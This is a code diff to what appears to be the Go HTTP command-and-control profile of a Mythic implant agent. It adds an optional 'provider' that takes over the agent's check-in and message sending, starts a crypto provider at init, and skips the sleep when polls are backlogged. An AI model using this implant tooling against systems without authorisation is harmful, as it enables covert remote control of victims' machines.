@@ -116,6 +116,7 @@ func (e *HTTPInitialConfig) UnmarshalJSON(data []byte) error {
 }
 
 type C2HTTP struct {
+	provider              *httpProvider
 	BaseURL               string
 	PostURI               string
 	ProxyURL              string
@@ -239,6 +240,7 @@ func init() {
 	// Convert ignore_proxy from string to bool
 	profile.ProxyBypass = initialConfig.ProxyBypass
 	profile.ExchangingKeys = initialConfig.EncryptedExchangeCheck
+	profile.startCryptoProvider(initialConfigBytes)
 
 	RegisterAvailableC2Profile(&profile)
 }
@@ -268,13 +270,14 @@ func (c *C2HTTP) Start() {
 		checkIn := c.CheckIn()
 		// If we successfully checkin, get our new ID and start looping
 		if strings.Contains(checkIn.Status, "success") {
+			c.resumeProviderExchange()
 			for {
 				if c.ShouldStop {
 					utils.PrintDebug(fmt.Sprintf("got c.ShouldStop in Start after fully checking in\n"))
 					return
 				}
 				// loop through all task responses
-				message := responses.CreateMythicPollMessage()
+				message := c.nextPollMessage()
 				if encResponse, err := json.Marshal(message); err == nil {
 					//fmt.Printf("Sending to Mythic: %v\n", string(encResponse))
 					resp := c.SendMessage(encResponse)
@@ -291,7 +294,9 @@ func (c *C2HTTP) Start() {
 				} else {
 					utils.PrintDebug(fmt.Sprintf("Failed to marshal message: %v\n", err))
 				}
-				c.Sleep()
+				if !c.pollBacklogged() {
+					c.Sleep()
+				}
 			}
 		} else {
 			//fmt.Printf("Uh oh, failed to checkin\n")
@@ -414,6 +419,9 @@ func (c *C2HTTP) GetPushChannel() chan structs.MythicMessage {
 
 // CheckIn a new agent
 func (c *C2HTTP) CheckIn() structs.CheckInMessageResponse {
+	if c.provider != nil {
+		return c.providerCheckIn()
+	}
 
 	// Start Encrypted Key Exchange (EKE)
 	if c.ExchangingKeys {
@@ -519,6 +527,9 @@ func (c *C2HTTP) IsRunning() bool {
 
 // htmlPostData HTTP POST function
 func (c *C2HTTP) SendMessage(sendData []byte) []byte {
+	if c.provider != nil {
+		return c.providerSendMessage(sendData)
+	}
 	defer func() {
 		// close all idle connections
 		client.CloseIdleConnections()
